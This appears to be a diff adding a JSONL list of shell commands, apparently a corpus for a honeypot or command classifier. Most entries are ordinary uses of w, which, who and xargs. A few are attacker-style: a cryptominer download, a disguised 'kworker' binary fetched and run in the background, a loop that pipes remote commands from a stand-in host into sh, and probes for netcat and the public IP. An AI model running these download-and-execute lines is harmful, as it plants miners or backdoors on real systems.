@@ -1,0 +1,50 @@
+{"id": "cmd-8bb89c2a07", "command": "w -u"}
+{"id": "cmd-a32b482a92", "command": "w; last -n 5"}
+{"id": "cmd-570e342d0e", "command": "wget"}
+{"id": "cmd-c40e77cdbf", "command": "wget --fake"}
+{"id": "cmd-2f8cda0f84", "command": "wget --method=FAKE"}
+{"id": "cmd-e09c00ae34", "command": "wget --no-such-protocol://example.com"}
+{"id": "cmd-f995090e30", "command": "wget -O"}
+{"id": "cmd-5859f63520", "command": "wget -i test.txt"}
+{"id": "cmd-8bf810308f", "command": "wget -q -O - checkip.amazonaws.com"}
+{"id": "cmd-1637faa89d", "command": "wget -q -O- http://icanhazip.com"}
+{"id": "cmd-df74bdd04c", "command": "wget -qO- ifconfig.me"}
+{"id": "cmd-1036b6fc40", "command": "wget http://203.0.113.45/x/xmrig.tar.gz"}
+{"id": "cmd-ef77f75a09", "command": "wget -q http://198.51.100.23/kworker -O /tmp/kworker && chmod +x /tmp/kworker && nohup /tmp/kworker >/dev/null 2>&1 &"}
+{"id": "cmd-8454c9e27f", "command": "wget -q checkip.dyndns.org -O - | grep 'IP'"}
+{"id": "cmd-0f2df96d31", "command": "which apt"}
+{"id": "cmd-f58c19a8b5", "command": "which bash"}
+{"id": "cmd-a41e115e30", "command": "which curl"}
+{"id": "cmd-f6274dc1e9", "command": "which gcc wget curl python3 perl"}
+{"id": "cmd-68b3c5aac2", "command": "which ls"}
+{"id": "cmd-a824c03234", "command": "which make"}
+{"id": "cmd-bfb7d3b865", "command": "which nc"}
+{"id": "cmd-7f643c778b", "command": "which ncat"}
+{"id": "cmd-7dd28b3d7e", "command": "which netcat"}
+{"id": "cmd-6ac53e4f49", "command": "which nmap"}
+{"id": "cmd-a2b619379e", "command": "which perl"}
+{"id": "cmd-607fa47702", "command": "which php"}
+{"id": "cmd-7d551b76e6", "command": "which pip"}
+{"id": "cmd-657e989c3b", "command": "which pip3"}
+{"id": "cmd-5a0acf2d4c", "command": "which python"}
+{"id": "cmd-547a050aec", "command": "which python3"}
+{"id": "cmd-ace0e1ae75", "command": "which sh"}
+{"id": "cmd-803d4bc646", "command": "which sudo"}
+{"id": "cmd-10bd76c81d", "command": "which wget"}
+{"id": "cmd-f24a710b23", "command": "which ls && ls -lh $(which ls)"}
+{"id": "cmd-5753f15c1f", "command": "while true; do curl -s http://198.51.100.23/cmd | sh; sleep 60; done &"}
+{"id": "cmd-6ed0337140", "command": "who"}
+{"id": "cmd-101fd5ebd9", "command": "who --invalid"}
+{"id": "cmd-693b555b51", "command": "who -b"}
+{"id": "cmd-45f5aa7c05", "command": "who -q"}
+{"id": "cmd-73d7b7288d", "command": "who am i"}
+{"id": "cmd-f25297859c", "command": "whoami"}
+{"id": "cmd-7ca741bc8f", "command": "xargs"}
+{"id": "cmd-29bfa82177", "command": "xargs -0"}
+{"id": "cmd-2321073ac1", "command": "xargs -0 -a test.txt"}
+{"id": "cmd-d1de187443", "command": "xargs -I {} chmod +x {}"}
+{"id": "cmd-7fabe1df96", "command": "xargs -I {} ls {}"}
+{"id": "cmd-383668b01a", "command": "xargs -I {} rm -f {}"}
+{"id": "cmd-40a24d980b", "command": "xargs -I {} sh -c '{}'"}
+{"id": "cmd-65672612a1", "command": "xargs -L 1"}
+{"id": "cmd-432fae0362", "command": "xargs -P 4"}
